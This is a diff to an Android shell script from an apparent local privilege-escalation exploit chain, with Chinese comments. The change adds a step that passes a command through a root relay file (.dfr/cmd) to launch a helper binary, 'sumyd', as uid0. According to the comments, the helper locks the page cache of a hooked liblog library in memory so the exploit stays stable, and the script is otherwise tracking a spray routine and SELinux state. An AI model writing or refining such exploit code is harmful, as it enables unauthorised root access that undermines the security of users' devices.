@@ -221,11 +221,17 @@ R="NO"; [ -f $TMP/.dfr/ready ] && R="YES"
 # 下次提权时 spray_once() 会先 pm enable 解禁，不影响重复提权。
 if [ "$R" = "YES" ]; then
   am force-stop $DF >/dev/null 2>&1
-  # 对照实验：电脑端 run.sh 结束后并不清库/禁用 DF app。
-  # 这里先去掉 pm clear / pm disable-user，只保留 force-stop，
-  # 观察是不是"在钩子生效期间清 DF 数据"导致收尾即崩。
+  # 启动 sumyd：由 r.sh 以 uid0 执行，mlock 住 h1 钩子所在的 liblog 页缓存，
+  # 防止 kswapd 回收/回写这些脏页导致后续崩溃（前人验证过的稳定化手段）。
+  # 这里通过 .dfr 下发，不占用 App 侧的 relay。
+  if [ -x $TMP/sumyd ]; then
+    echo "chmod 755 $TMP/sumyd; setsid $TMP/sumyd </dev/null >/dev/null 2>&1 &" > $TMP/.dfr/cmd 2>/dev/null
+    sleep 1
+    : > $TMP/.dfr/cmd 2>/dev/null
+    say "sumyd started"
+  fi
   sync
-  say "DF force-stopped (clear/disable skipped)"
+  say "DF force-stopped"
 fi
 say "end ready=$R enf=`getenforce` up=$(ts)"
 sync
